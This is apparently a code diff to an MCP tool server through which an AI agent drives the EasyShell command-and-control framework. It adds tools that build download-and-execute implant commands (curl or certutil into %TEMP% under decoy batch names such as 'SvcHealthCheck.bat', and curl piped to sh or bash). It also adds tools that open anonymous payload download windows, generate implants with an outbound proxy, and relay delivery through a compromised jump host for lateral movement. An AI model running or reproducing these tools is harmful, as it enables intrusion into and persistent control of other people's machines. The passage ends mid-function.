@@ -19,6 +19,7 @@ import base64
 import json
 import logging
 import os
+import random
 import re
 import socket
 import subprocess
@@ -2117,8 +2118,371 @@ async def easyshell_add_listener(
     }
     resp = await api.post("listener/add", json_body=body)
     if _ok(resp):
-        return f"已添加监听器 {listener_type} {listen_address}"
+        msg = f"已添加监听器 {listener_type} {listen_address}"
+        connect = connect_address.strip()
+        cparts = _parse_oneclick_connect(connect, listener_type)
+        chost = str(cparts.get("host") or "")
+        if _is_private_ipv4(chost):
+            msg += (
+                f"\n注：connect={connect} 指向内网地址。"
+                "若这是跳板机/级联桥地址，一键上线命令拉不到（分阶段端点在监听器自己的端口上）；"
+                "内网横向请直接用 easyshell_cascade_deliver。"
+            )
+        return msg
     return f"失败: {_err(resp)}"
+
+
+# ============================================================
+# 监听器一键上线（分阶段脚本 / 临时窗口）
+#
+# 为什么要有这一组工具：
+#   控制台里「一键上线」命令是**前端现拼**的（easyshell_web/src/views/listener/listener.vue
+#   的 onlineWindowsOneLiner / onlineLinuxOneLiner / onlineMacOneLiner），服务端只负责：
+#     1) 系统设置 one_click_stage_path（默认 /file）决定脚本路径；
+#     2) GET <scheme>://<connectAddress><basePath><path>[/win] 直接吐脚本 / PE；
+#     3) 这个 GET 只有在「永久开关 one_click_stage_enabled」或「该监听器的临时窗口」内
+#        才放行，否则 http.NotFound —— 目标上 curl/certutil 拿到的就是 404。
+#   临时窗口默认 900 秒（15 分钟，服务端 defaultStageTempUnlockSec），上限 3600 秒；
+#   窗口只存在内存里，TeamServer 重启即失效。所以命令**每次都要重新获取**：
+#   先重新开窗，再拿一条新命令（Windows 落地文件名也会换）。
+# ============================================================
+
+_ONE_CLICK_TYPES = {"websocket", "tcp", "http-beacon", "https-beacon", "doh"}
+_ONE_CLICK_DEFAULT_PATH = "/file"   # 服务端 defaultOneClickStagePath
+_ONE_CLICK_TEMP_SEC = 900           # 服务端 defaultStageTempUnlockSec / defaultWebDeliveryTempUnlockSec
+_ONE_CLICK_MAX_SEC = 3600           # 服务端 maxTempUnlockSec
+# 与 easyshell_web/src/views/listener/procnamesConfig.ts（服务端 metainfo 同名表）保持一致
+_ONE_CLICK_BAT_NAMES = (
+    "PrefSyncTask.bat",
+    "SvcHealthCheck.bat",
+    "LocaleUpdate.bat",
+    "RelayBootstrap.bat",
+    "DeskPrefsRun.bat",
+)
+
+
+def _clamp_unlock_seconds(seconds: int) -> int:
+    try:
+        sec = int(seconds)
+    except (TypeError, ValueError):
+        return _ONE_CLICK_TEMP_SEC
+    if sec <= 0:
+        return _ONE_CLICK_TEMP_SEC
+    return min(sec, _ONE_CLICK_MAX_SEC)
+
+
+def _oneclick_type_supported(listener_type: str) -> bool:
+    """KCP/UDP、DNS、OSS 没有 curl/certutil 能拉的 HTTP 端点，不支持一键命令。"""
+    return str(listener_type or "").strip().lower() in _ONE_CLICK_TYPES
+
+
+def _parse_oneclick_connect(connect: str, listener_type: str = "") -> dict:
+    """把监听器的 ConnectAddress 拆成 scheme/host/port/basePath。
+
+    规则与前端 parseConnectForOnline 一致：支持 `https://`、`host:port`、
+    `host:port/prefix`、`[ipv6]:port`，以及 `a|b` 这种多地址取第一个。
+    """
+    c = str(connect or "").strip()
+    if "|" in c:
+        c = c.split("|", 1)[0].strip()
+    scheme = "http"
+    low = c.lower()
+    if low.startswith("https://"):
+        scheme, c = "https", c[8:].strip()
+    elif low.startswith("http://"):
+        c = c[7:].strip()
+    elif str(listener_type or "").strip().lower() in ("https-beacon", "doh"):
+        scheme = "https"
+    base_path = ""
+    slash = c.find("/")
+    if slash >= 0:
+        base_path = c[slash:]
+        if len(base_path) > 1 and base_path.endswith("/"):
+            base_path = base_path[:-1]
+        if base_path == "/":
+            base_path = ""
+        c = c[:slash]
+    host = c
+    port = "443" if scheme == "https" else "80"
+    if c.startswith("["):
+        end = c.find("]")
+        if end > 0:
+            host = c[: end + 1]
+            rest = c[end + 1:]
+            if rest.startswith(":"):
+                port = rest[1:] or port
+    else:
+        i = c.rfind(":")
+        if i > 0:
+            host, port = c[:i], (c[i + 1:] or port)
+    return {"scheme": scheme, "host": host, "port": port, "basePath": base_path}
+
+
+def _fmt_host_port(host: str, port: str) -> str:
+    if ":" in host and not host.startswith("["):
+        return f"[{host}]:{port}"
+    return f"{host}:{port}"
+
+
+def _oneclick_needs_small_payload(connect: str) -> bool:
+    """云函数出口（腾讯 SCF / API 网关）单包小，脚本必须落 UPX 版（-u）。"""
+    c = str(connect or "").strip().lower()
+    if "|" in c:
+        c = c.split("|", 1)[0].strip()
+    return any(k in c for k in ("tencentscf.com", "apigw.tencentcs.com", "scf.tencentcloudapi.com"))
+
+
+def _oneclick_stage_path(cfg_path: str, connect: str, os_name: str, legacy_upx: bool) -> str:
+    base = str(cfg_path or "").strip() or _ONE_CLICK_DEFAULT_PATH
+    if not base.startswith("/"):
+        base = "/" + base
+    if len(base) > 1 and base.endswith("/"):
+        base = base[:-1]
+    force_upx = bool(legacy_upx) or _oneclick_needs_small_payload(connect)
+    if os_name == "windows":
+        base = f"{base}/win"
+    return f"{base}-u" if force_upx else base
+
+
+def build_oneclick_command(
+    os_name: str = "windows",
+    connect: str = "",
+    listener_type: str = "",
+    stage_path: str = _ONE_CLICK_DEFAULT_PATH,
+    legacy_upx: bool = False,
+    filename: str = "",
+) -> dict:
+    """纯函数：按控制台同一套规则拼一键上线命令（不联网，便于离线回归）。
+
+    返回 {"ok": True, "os", "url", "stage_path", "command", "filename"}
+    或 {"ok": False, "error": "..."}。
+    """
+    osn = str(os_name or "windows").strip().lower()
+    if osn in ("win", "win32", "windows"):
+        osn = "windows"
+    elif osn in ("linux", "unix"):
+        osn = "linux"
+    elif osn in ("darwin", "mac", "macos", "osx"):
+        osn = "darwin"
+    else:
+        return {"ok": False, "error": f"os_name 必须是 windows / linux / darwin（收到 {os_name}）"}
+
+    parsed = _parse_oneclick_connect(connect, listener_type)
+    if not parsed["host"]:
+        return {"ok": False, "error": "监听器没有可用的连接地址（ConnectAddress 为空）"}
+    base_url = (
+        f"{parsed['scheme']}://{_fmt_host_port(parsed['host'], parsed['port'])}{parsed['basePath']}"
+    )
+    path = _oneclick_stage_path(stage_path, connect, osn, legacy_upx)
+    url = base_url + path
+    insecure = " -k" if parsed["scheme"] == "https" else ""
+    wget_insecure = " --no-check-certificate" if parsed["scheme"] == "https" else ""
+
+    name = ""
+    if osn == "windows":
+        name = str(filename or "").strip() or random.choice(_ONE_CLICK_BAT_NAMES)
+        if not name.lower().endswith((".bat", ".cmd", ".exe")):
+            name += ".bat"
+        tmp = f"%TEMP%\\{name}"
+        command = (
+            f'(curl.exe -fsSL{insecure} -o "{tmp}" "{url}" && call "{tmp}") '
+            f'|| (certutil.exe -urlcache -split -f {url} "{tmp}" && call "{tmp}")'
+        )
+    elif osn == "linux":
+        command = f"(curl -fsSL{insecure} -m180 '{url}'||wget -T180 -q{wget_insecure} '{url}')|sh"
+    else:  # darwin
+        command = f'/bin/bash -c "$(curl -fsSL{insecure} -m180 \'{url}\')"'
+
+    return {"ok": True, "os": osn, "url": url, "stage_path": path, "command": command, "filename": name}
+
+
+async def _settings_map(api) -> dict:
+    """系统设置读成 {Name: Value}；读失败就当全空（按默认值继续，不让工具整体失败）。"""
+    try:
+        resp = await api.get("settings/list")
+    except Exception:
+        return {}
+    if not _ok(resp):
+        return {}
+    rows = resp.get("data") or []
+    out: dict[str, str] = {}
+    if isinstance(rows, list):
+        for r in rows:
+            if isinstance(r, dict) and r.get("Name"):
+                out[str(r["Name"])] = str(r.get("Value", ""))
+    return out
+
+
+def _bool_setting(settings: dict, name: str) -> bool:
+    return str(settings.get(name, "")).strip().lower() in ("true", "1", "yes")
+
+
+def _fmt_until(until_unix: int) -> str:
+    try:
+        return time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(int(until_unix)))
+    except Exception:
+        return str(until_unix)
+
+
+async def _pick_listener(api, listen_address: str) -> tuple[Optional[dict], str]:
+    """按监听地址挑监听器；留空则挑第一个「运行中 + 类型支持一键」的。"""
+    resp = await api.get("listener/list", params={"page": 1, "page_size": 500})
+    if not _ok(resp):
+        return None, f"查询监听器失败: {_err(resp)}"
+    data = resp.get("data") or {}
+    items = data if isinstance(data, list) else (data.get("list") or [])
+    rows = [it for it in items if isinstance(it, dict)]
+    if not rows:
+        return None, "无监听器，先 easyshell_add_listener 建一个"
+    want = str(listen_address or "").strip()
+    if want:
+        for it in rows:
+            if str(it.get("ListenAddress", "")).strip() == want:
+                return it, ""
+        addrs = ", ".join(str(it.get("ListenAddress", "?")) for it in rows[:8])
+        return None, f"没找到监听地址 {want}；现有：{addrs}"
+    for it in rows:
+        if it.get("Status") == 1 and _oneclick_type_supported(it.get("Type", "")):
+            return it, ""
+    for it in rows:
+        if _oneclick_type_supported(it.get("Type", "")):
+            return it, ""
+    return None, "现有监听器类型都不支持一键上线（需 websocket/tcp/http-beacon/https-beacon/doh）"
+
+
+@mcp.tool()
+async def easyshell_listener_stage_unlock(listen_address: str, duration_seconds: int = 900) -> str:
+    """临时开放监听器上的一键脚本路径与分阶段下载（默认 900 秒 = 15 分钟，上限 3600）。
+
+    只开窗口、不返回命令。窗口过期后目标拉脚本会 404，需要重新调用一次。
+    系统设置开了「监听器一键上线（永久）」时不需要调用本工具。
+
+    Args:
+        listen_address: 监听地址（必须与监听器表里的 ListenAddress 完全一致）
+        duration_seconds: 窗口时长，默认 900（15 分钟），服务端上限 3600
+    """
+    api = _get_api()
+    addr = str(listen_address or "").strip()
+    if not addr:
+        return "listen_address 必填（如 0.0.0.0:8080）"
+    sec = _clamp_unlock_seconds(duration_seconds)
+    settings = await _settings_map(api)
+    permanent = _bool_setting(settings, "one_click_stage_enabled")
+    resp = await api.post(
+        "listener/stage-temp-unlock", json_body={"listenAddress": addr, "durationSeconds": sec}
+    )
+    if not _ok(resp):
+        return f"开窗失败: {_err(resp)}"
+    d = resp.get("data") or {}
+    lines = [
+        f"已临时开放 {addr} 的一键脚本路径与分阶段下载",
+        f"  有效期: {d.get('seconds', sec)} 秒（至 {_fmt_until(d.get('until') or 0)}）",
+    ]
+    if permanent:
+        lines.append("  注：系统设置已永久开启 one_click_stage_enabled，本窗口非必需")
+    lines.append("  窗口在内存里，TeamServer 重启即失效；过期后重新开窗并重新取命令")
+    return "\n".join(lines)
+
+
+@mcp.tool()
+async def easyshell_oneclick_command(
+    listen_address: str = "",
+    os_name: str = "windows",
+    stage_path: str = "",
+    legacy_upx: bool = False,
+    filename: str = "",
+    duration_seconds: int = 900,
+    unlock: bool = True,
+) -> str:
+    """生成监听器的「一键上线」命令（可直接在目标 shell / webshell 里执行）。
+
+    与控制台「一键上线」等价：按监听器 ConnectAddress 拼出脚本 URL，
+    Windows 落 `%TEMP%\\<随机名>.bat`（curl.exe，回退 certutil），Linux `|sh`，macOS `bash -c`。
+    默认先开一个 15 分钟窗口（系统设置已永久开启时跳过）；窗口过期后必须**重新获取命令**。
+
+    Args:
+        listen_address: 监听地址；留空则自动挑第一个运行中且支持一键的监听器
+        os_name: windows | linux | darwin
+        stage_path: 覆盖系统设置 one_click_stage_path（单段路径，如 /file、/update）
+        legacy_upx: 强制用 UPX 小体积脚本（-u）；腾讯 SCF / API 网关出口会自动启用
+        filename: Windows 落地文件名（默认随机取内置名单里的名字）
+        duration_seconds: 临时窗口时长，默认 900（15 分钟），上限 3600
+        unlock: 是否顺便开窗（已永久开启时可设 False）
+    """
+    api = _get_api()
+    lis, why = await _pick_listener(api, listen_address)
+    if not lis:
+        return why
+    ltype = str(lis.get("Type", "")).strip()
+    addr = str(lis.get("ListenAddress", "")).strip()
+    connect = str(lis.get("ConnectAddress", "")).strip()
+    if not _oneclick_type_supported(ltype):
+        return (
+            f"监听器 {addr}（{ltype}）不支持一键上线：KCP/UDP、DNS、OSS 没有 curl/certutil 能拉的 HTTP 端点。\n"
+            "改用 websocket / tcp / http-beacon / https-beacon / doh，或用 easyshell_gen_payload 生成客户端。"
+        )
+    if lis.get("Status") != 1:
+        return f"监听器 {addr}（{ltype}）是停止状态，先 easyshell_listener_control('open', '{addr}')"
+
+    settings = await _settings_map(api)
+    permanent = _bool_setting(settings, "one_click_stage_enabled")
+    cfg_path = str(stage_path or "").strip() or str(settings.get("one_click_stage_path") or "").strip()
+    built = build_oneclick_command(
+        os_name=os_name,
+        connect=connect,
+        listener_type=ltype,
+        stage_path=cfg_path or _ONE_CLICK_DEFAULT_PATH,
+        legacy_upx=legacy_upx,
+        filename=filename,
+    )
+    if not built.get("ok"):
+        return f"生成失败: {built.get('error')}"
+
+    out = [
+        f"监听器: {ltype}://{connect}（listen {addr}）",
+        f"脚本 URL: {built['url']}",
+    ]
+    if permanent:
+        out.append("窗口: 系统设置已永久开启 one_click_stage_enabled（无 15 分钟限制）")
+    elif unlock:
+        sec = _clamp_unlock_seconds(duration_seconds)
+        resp = await api.post(
+            "listener/stage-temp-unlock", json_body={"listenAddress": addr, "durationSeconds": sec}
+        )
+        if not _ok(resp):
+            out.append(f"窗口: 开窗失败 → {_err(resp)}（目标拉脚本会 404）")
+        else:
+            d = resp.get("data") or {}
+            out.append(
+                f"窗口: 已临时开放 {d.get('seconds', sec)} 秒（至 {_fmt_until(d.get('until') or 0)}），"
+                "过期后命令行会 404，需重新获取"
+            )
+    else:
+        out.append("窗口: 未开窗（unlock=False）；系统永久开关未开时目标会拿到 404")
+    out.append("")
+    out.append(f"[{built['os']}] 一键上线命令：")
+    out.append(built["command"])
+    out.append("")
+    out.append(
+        "提醒：窗口 15 分钟、只存在内存里；每次上线前重新 easyshell_oneclick_command 取新命令"
+        "（Windows 落地名也会换），不要复用旧的。"
+    )
+    # 级联护栏：一键命令里的 URL 用的是 connect 地址。connect 指向内网 IP 时，
+    # 只有「能访问那个内网地址」的主机才拉得到 —— 内网子机通常访问不到，属于白跑。
+    try:
+        parts = _parse_oneclick_connect(connect, ltype)
+        chost = str(parts.get("host") or "")
+        if _is_private_ipv4(chost):
+            out += [
+                "",
+                f"⚠ 级联护栏：该监听器 connect={connect} 指向内网地址。",
+                "  这条命令只适合「能访问该地址的主机」；若目标是内网深处、只能到跳板机，",
+                "  请改用 easyshell_cascade_deliver（它把 URL 指向跳板机并带 ?proxy= 桥地址），",
+                "  否则子机会一直拉不动载荷、也连不上 C2。",
+            ]
+    except Exception:
+        pass
+    return "\n".join(out)
 
 
 # ============================================================
@@ -2166,6 +2530,7 @@ async def easyshell_gen_payload(
     implant_lang: str = "rust",
     legacy_upx: bool = False,
     remark: str = "MCP 生成载荷",
+    outbound_proxy: str = "",
 ) -> str:
     """生成植入体 PE/ELF 并保存到本机（对应 Web /Server 客户端生成）。
 
@@ -2178,6 +2543,10 @@ async def easyshell_gen_payload(
         implant_lang: rust | go（go 仅 windows）
         legacy_upx: 是否 UPX 压缩
         remark: 签发备注（必填，<=128 字符；写进「已签发」台账，默认「MCP 生成载荷」）
+        outbound_proxy: 出口代理（级联用），如 tcp://192.168.2.3:10800 —— 与控制台
+            「级联上线 → 出口代理」一致；留空就是直连载荷。
+            **级联上线时这里必须填桥地址**（easyshell_cascade_bridge 的返回），
+            否则生成的客户端去直连 TeamServer，内网子机永远上不来。
     """
     api = _get_api()
     body = {
@@ -2189,6 +2558,14 @@ async def easyshell_gen_payload(
         "legacyUpx": legacy_upx,
         "remark": (remark.strip() or "MCP 生成载荷")[:128],
     }
+    proxy = str(outbound_proxy or "").strip()
+    if proxy:
+        if not re.match(r"^(tcp|socks5|http|https)://\S+:\d+", proxy):
+            return (
+                f"outbound_proxy 格式不对: {proxy!r}；应为 tcp://<跳板机IP>:<桥端口>"
+                "（easyshell_cascade_bridge 的返回地址）或 socks5://host:port"
+            )
+        body["outboundProxy"] = proxy
     try:
         data = await api.download_binary("client/GenServer", json_body=body, timeout=300)
     except Exception as e:
@@ -2198,7 +2575,8 @@ async def easyshell_gen_payload(
     p = Path(output_path)
     p.parent.mkdir(parents=True, exist_ok=True)
     p.write_bytes(data)
-    return f"已生成 {len(data)} bytes → {output_path}（{os_type}/{arch_type} {implant_lang}）"
+    tail = f"；出口代理={proxy}" if proxy else ""
+    return f"已生成 {len(data)} bytes → {output_path}（{os_type}/{arch_type} {implant_lang}{tail}）"
 
 
 @mcp.tool()
@@ -2253,8 +2631,22 @@ async def easyshell_start_webdelivery(
     filename: str = "",
     pass_phrase: str = "",
     use_sgn: bool = False,
+    unlock_anonymous: bool = True,
+    unlock_seconds: int = 900,
+    outbound_proxy: str = "",
+    download_host: str = "",
 ) -> str:
     """启动 Web 投递（HTTP 下载植入体）。
+
+    注意：投递端口的下载默认**是关的**——系统设置 `webdelivery_anonymous_enabled` 关着时，
+    GET /<文件名> 直接 404（服务端 gatedWebDeliveryBytesHandler → http.NotFound）。
+    所以本工具默认顺手开一个 900 秒（15 分钟）的临时匿名窗口，过期后需
+    easyshell_webdelivery_control('temp-unlock') 重新开，或到系统设置开永久开关。
+
+    级联场景：Web 投递只是**兜底**（首选 easyshell_cascade_deliver）。真要用时：
+      · outbound_proxy 必须填桥地址，否则载荷是直连的；
+      · download_host 填子机可达的地址（通常是跳板机 IP + 中继端口），
+        并把投递端口中继过去（easyshell_start_backward_tunnel）。
 
     Args:
         listener: protocol://connectAddress
@@ -2264,6 +2656,10 @@ async def easyshell_start_webdelivery(
         filename: 下载文件名（可空，自动默认）
         pass_phrase: 植入体密码
         use_sgn: stage 模式 SGN（若适用）
+        unlock_anonymous: 启动后是否开临时匿名下载窗口（默认 True）
+        unlock_seconds: 临时窗口时长，默认 900，上限 3600
+        outbound_proxy: 出口代理（级联桥地址），留空=直连载荷
+        download_host: 下载 URL 用的主机名/IP（子机视角）；留空=监听器 ConnectAddress
     """
     api = _get_api()
     body = {
@@ -2275,27 +2671,57 @@ async def easyshell_start_webdelivery(
         "pass": pass_phrase,
         "sgn": use_sgn,
     }
+    proxy = str(outbound_proxy or "").strip()
+    if proxy:
+        body["outboundProxy"] = proxy
+    if str(download_host or "").strip():
+        body["download_host"] = str(download_host).strip()
     resp = await api.post("webdelivery/start", json_body=body)
-    if _ok(resp):
-        await asyncio.sleep(0.5)
-        lst = await api.get("webdelivery/list")
-        url = ""
-        if _ok(lst):
-            for w in lst.get("data") or []:
-                if str(w.get("ListeningPort", "")) == str(port):
-                    url = w.get("ServerAddress") or w.get("DownloadURL") or ""
-                    break
-        return f"Web 投递已启动 端口 {port}" + (f"\n下载: {url}" if url else "")
-    return f"失败: {_err(resp)}"
+    if not _ok(resp):
+        return f"失败: {_err(resp)}"
+
+    await asyncio.sleep(0.5)
+    lst = await api.get("webdelivery/list")
+    url = ""
+    if _ok(lst):
+        for w in lst.get("data") or []:
+            if str(w.get("ListeningPort", "")) == str(port):
+                url = w.get("ServerAddress") or w.get("DownloadURL") or ""
+                break
+    lines = [f"Web 投递已启动 端口 {port}" + (f"\n下载: {url}" if url else "")]
+
+    settings = await _settings_map(api)
+    if _bool_setting(settings, "webdelivery_anonymous_enabled"):
+        lines.append("下载窗口: 系统设置 webdelivery_anonymous_enabled 已开（永久，不会 404）")
+    elif unlock_anonymous:
+        sec = _clamp_unlock_seconds(unlock_seconds)
+        u = await api.post(
+            "webdelivery/temp-unlock", json_body={"port": str(port), "durationSeconds": sec}
+        )
+        if _ok(u):
+            d = u.get("data") or {}
+            lines.append(
+                f"下载窗口: 已临时开放 {d.get('seconds', sec)} 秒（至 {_fmt_until(d.get('until') or 0)}）；"
+                "过期后下载 404，重新 temp-unlock 即可"
+            )
+        else:
+            lines.append(f"下载窗口: 开窗失败 → {_err(u)}（目标下载会 404）")
+    else:
+        lines.append("下载窗口: 未开窗（unlock_anonymous=False）；系统永久开关未开时下载 404")
+    return "\n".join(lines)
 
 
 @mcp.tool()
-async def easyshell_webdelivery_control(action: str, port: str) -> str:
+async def easyshell_webdelivery_control(action: str, port: str, duration_seconds: int = 900) -> str:
     """控制 Web 投递：close | delete | open | temp-unlock | temp-revoke。
+
+    temp-unlock 用于放行匿名下载（默认 900 秒 = 15 分钟）：系统设置
+    `webdelivery_anonymous_enabled` 关着时，没窗口的下载一律 404。
 
     Args:
         action: close/delete/open/temp-unlock/temp-revoke
         port: Web 投递端口
+        duration_seconds: 仅 temp-unlock 生效，默认 900，上限 3600
     """
     api = _get_api()
     action = action.strip().lower()
@@ -2311,11 +2737,17 @@ async def easyshell_webdelivery_control(action: str, port: str) -> str:
         return "action 必须是 close / delete / open / temp-unlock / temp-revoke"
     body: dict = {"port": port}
     if action == "temp-unlock":
-        body["durationSeconds"] = 900
+        body["durationSeconds"] = _clamp_unlock_seconds(duration_seconds)
     resp = await api.post(path_map[action], json_body=body)
-    if _ok(resp):
-        return f"Web 投递 {port} 已 {action}"
-    return f"失败: {_err(resp)}"
+    if not _ok(resp):
+        return f"失败: {_err(resp)}"
+    if action == "temp-unlock":
+        d = resp.get("data") or {}
+        return (
+            f"Web 投递 {port} 已 temp-unlock：{d.get('seconds', body.get('durationSeconds'))} 秒"
+            f"（至 {_fmt_until(d.get('until') or 0)}）"
+        )
+    return f"Web 投递 {port} 已 {action}"
 
 
 @mcp.tool()
@@ -3263,15 +3695,856 @@ async def site_tunnel_stop(tunnel_id: str) -> str:
 #   注册在 easyshell_* 之后，命名不与既有工具冲突（skill 文档引用的 easyshell_* 不变）。
 # ============================================================
 # ============================================================
-# 级联（cascade）专项工具：多级级联建桥 + 端到端自检
+# 级联投递（cascade delivery）：内网横向时「马子怎么送过去」
 #
-#   easyshell_cascade_bridge  —— 在父机上创建/复用「级联上线桥」（relay-address）
-#   easyshell_cascade_verify  —— 建隧道→探测→清理，一条命令验收级联链路
+# 现场问题（2026-12-13）：级联上线只有「生成带出口代理的客户端」这一条路，
+# 但客户端的字节要送到子机手上 —— TeamServer 到子机网络不通，Web 投递、一键上线、
+# 文件上传全都够不着。执棋于是一直在「建监听器 → 取一键命令 → 命令拉不到」里打转。
+#
+# 正确的物理链路只有一条：
+#   子机可以访问跳板机（父机），父机可以访问 TeamServer。
+#   所以让父机开一个反向隧道，把「子机的 HTTP 请求」一路中继回 TeamServer 的 C2 端口，
+#   共用监听器现成的分阶段下载端点（/file/<arch>?proxy=<桥地址>）：
+#
+#     子机 ──HTTP──> 父机:<中继端口> ──隧道──> TeamServer:127.0.0.1:<C2端口>
+#                                              └─ 分阶段端点按 ?proxy= 现场生成
+#                                                 带 outboundProxy 的植入体 → 字节回流
+#
+#   子机跑起来后先连父机的级联桥（tcp://父机:桥端口），桥把它桥接回 C2 监听器，
+#   TeamServer 按「到达的 C2 端口」反查父机、自动落 parent/child 拓扑。
+#
+# 这套设计的好处：
+#   · 不用 Web 投递（少一个监听端口、少一道匿名下载窗口）；
+#   · 不用把客户端文件传到父机磁盘（父机只做 TCP 中继，不落文件）；
+#   · 一键命令的脚本/二进制仍在监听器端点上，路径、UA、PE 资源与服务端完全一致；
+#   · 多级级联逐级重复同一段逻辑（每级只是换「父机」和「桥」）。
+#
+# 什么时候不走这里（easyshell_cascade_plan 会给出判定）：
+#   · 子机能直连 TeamServer → 用 easyshell_oneclick_command，别级联；
+#   · 桥端口建不起来 → 换端口 / 指定 relay_ip（多网卡）；
+#   · 监听器是 kcp/dns/oss → 没有 HTTP 分阶段端点，改用 websocket/tcp 监听器。
+# ============================================================
+
+_CASCADE_LISTENER_TYPES = ("websocket", "tcp")
+
+# 分阶段端点 arch 段（与服务端 stageArchToOSArch 一一对应）。
+_CASCADE_STAGE_ARCH = {
+    ("windows", "amd64"): "w64",
+    ("windows", "x64"): "w64",
+    ("windows", "386"): "w32",
+    ("windows", "x86"): "w32",
+    ("linux", "amd64"): "l64",
+    ("linux", "x64"): "l64",
+    ("linux", "386"): "l32",
+    ("linux", "x86"): "l32",
+    ("linux", "arm"): "a32",
+    ("linux", "arm64"): "a64",
+    ("linux", "loong64"): "l128",
+    ("linux", "loongarch64"): "l128",
+    ("darwin", "amd64"): "darwin_amd64",
+    ("darwin", "arm64"): "darwin_arm64",
+}
+
+_CASCADE_DELIVER_PORTS = (18080, 18081, 18082, 28080, 38080)
+
+
+def _stage_arch_segment(os_name: str, arch: str) -> str:
+    key = (str(os_name or "").strip().lower(), str(arch or "").strip().lower())
+    if key[0] in ("win", "win32", "windows"):
+        key = ("windows", key[1])
+    seg = _CASCADE_STAGE_ARCH.get(key)
+    if seg:
+        return seg
+    raise ValueError(
+        f"不支持的 os/arch 组合: {os_name}/{arch}；"
+        "可用: windows/amd64|386, linux/amd64|386|arm64|arm|loong64, darwin/amd64|arm64"
+    )
+
+
+def _listener_port_of(row: dict) -> str:
+    """监听地址取端口：0.0.0.0:8080 / [::]:8080 / 8080 三种写法。"""
+    addr = str(row.get("ListenAddress", "")).strip()
+    if not addr:
+        addr = str(row.get("ConnectAddress", "")).strip()
+    addr = re.sub(r"^[a-zA-Z]+://", "", addr)
+    if addr.startswith("["):
+        end = addr.find("]")
+        if end > 0 and addr[end + 1:].startswith(":"):
+            return addr[end + 2:]
+        return ""
+    if addr.count(":") == 1:
+        return addr.split(":", 1)[1]
+    return addr if addr.isdigit() else ""
+
+
+async def _fetch_listeners(api) -> list[dict]:
+    resp = await api.get("listener/list", params={"page": 1, "page_size": 500})
+    if not _ok(resp):
+        return []
+    data = resp.get("data") or {}
+    items = data if isinstance(data, list) else (data.get("list") or [])
+    return [it for it in items if isinstance(it, dict)]
+
+
+def _pick_cascade_listener(rows: list[dict], want: str) -> tuple[Optional[dict], str]:
+    """挑一条「有 HTTP 分阶段端点 + 运行中」的监听器（websocket/tcp）。
+
+    规则（与 server side relayEnsureListener 一致）：
+      · 指定了 listen_address → 必须精确命中，且类型/状态合法；
+      · 没指定 → 优先运行中的 websocket/tcp，其次停止态（提示先 open）；
+      · kcp/dns/oss 一律拒绝（没有 curl/certutil 能拉的 HTTP 端点）。
+    """
+    want = str(want or "").strip()
+    usable: list[dict] = []
+    stopped: list[dict] = []
+    unsupported: list[str] = []
+    for it in rows:
+        ltype = str(it.get("Type", "")).strip().lower()
+        if want and str(it.get("ListenAddress", "")).strip() != want:
+            continue
+        if ltype not in _CASCADE_LISTENER_TYPES:
+            if want:
+                unsupported.append(ltype or "?")
+            continue
+        (usable if it.get("Status") == 1 else stopped).append(it)
+    if want:
+        if usable:
+            return usable[0], ""
+        if stopped:
+            return stopped[0], "监听器处于停止状态，已按停止态继续（需要先 open 才能拉脚本）"
+        if unsupported:
+            return None, (
+                f"监听器 {want} 是 {unsupported[0]}：没有 HTTP 分阶段端点，级联投递只能走 "
+                "websocket / tcp 监听器"
+            )
+        return None, f"没有监听地址为 {want} 的监听器（先 easyshell_list_listeners 看一眼）"
+    if usable:
+        return usable[0], ""
+    if stopped:
+        return stopped[0], "所有 ws/tcp 监听器都处于停止状态，先 easyshell_listener_control('open', …)"
+    return None, "没有 websocket/tcp 监听器；级联投递需要一条（easyshell_add_listener）"
+
+
+def _is_private_ipv4(host: str) -> bool:
+    parts = str(host or "").strip().split(".")
+    if len(parts) != 4:
+        return False
+    try:
+        a, b = int(parts[0]), int(parts[1])
+    except ValueError:
+        return False
+    return a == 10 or (a == 172 and 16 <= b <= 31) or (a == 192 and b == 168)
+
+
+def _same_subnet24(a: str, b: str) -> bool:
+    pa, pb = str(a or "").strip().split("."), str(b or "").strip().split(".")
+    if len(pa) != 4 or len(pb) != 4:
+        return False
+    return pa[0] == pb[0] and pa[1] == pb[1] and pa[2] == pb[2]
+
+
+def _pick_relay_ip(parent: dict, child_host: str) -> tuple[str, str]:
+    """父机的中继网卡：优先与子机同 /24，其次手动级联 IP > 内网 IP > 外网 IP。"""
+    relay_manual = str(parent.get("RelayIP", "") or "").strip()
+    internal = str(parent.get("InternalIP", "") or "").strip()
+    external = str(parent.get("ExternalIP", "") or "").strip()
+    child = str(child_host or "").strip()
+    if child:
+        for ip in (relay_manual, internal, external):
+            if ip and ip != "?" and _same_subnet24(ip, child):
+                return ip, f"中继网卡 {ip}（与子机 {child} 同 /24）"
+    for ip, src in ((relay_manual, "手动级联IP"), (internal, "内网IP"), (external, "外网IP")):
+        if ip and ip != "?":
+            return ip, f"中继网卡 {ip}（{src}；子机网段与父机不同段，必要时手动指定 relay_ip）"
+    return "", "父机没有可用 IP（RelayIP/内网IP/外网IP 全空）"
+
+
+async def _stage_window(api, listen_address: str, seconds: int) -> str:
+    """开分阶段端点窗口（永久开关已开时直接返回说明）。"""
+    settings = await _settings_map(api)
+    if _bool_setting(settings, "one_click_stage_enabled"):
+        return "分阶段端点: 系统设置已永久开启（无窗口限制）"
+    sec = _clamp_unlock_seconds(seconds)
+    resp = await api.post(
+        "listener/stage-temp-unlock", json_body={"listenAddress": listen_address, "durationSeconds": sec}
+    )
+    if not _ok(resp):
+        return f"分阶段端点: 开窗失败 → {_err(resp)}（子机拉载荷会 404）"
+    d = resp.get("data") or {}
+    return (
+        f"分阶段端点: 已临时开放 {d.get('seconds', sec)} 秒（至 {_fmt_until(d.get('until') or 0)}）"
+    )
+
+
+def _listener_local_host(row: dict, api) -> str:
+    """C2 监听器在 TeamServer 侧的可直连地址（隧道/自检的 LocalAddr 用它）。
+
+    监听地址可能是 0.0.0.0 / ::（通配）、也可能是某块具体网卡；只有通配时才回落到
+    TeamServer 主机名 —— 写死 127.0.0.1 在「只绑了内网网卡」的部署上会拨不通。
+    """
+    addr = str(row.get("ListenAddress", "")).strip()
+    addr = re.sub(r"^[a-zA-Z]+://", "", addr)
+    host = ""
+    if addr.startswith("["):
+        end = addr.find("]")
+        host = addr[1:end] if end > 0 else ""
+    elif addr.count(":") == 1:
+        host = addr.split(":", 1)[0]
+    if host and host not in ("0.0.0.0", "::", "*"):
+        return host
+    try:
+        h = (httpx.URL(api.base_url).host or "").strip()
+        if h:
+            return h
+    except Exception:
+        pass
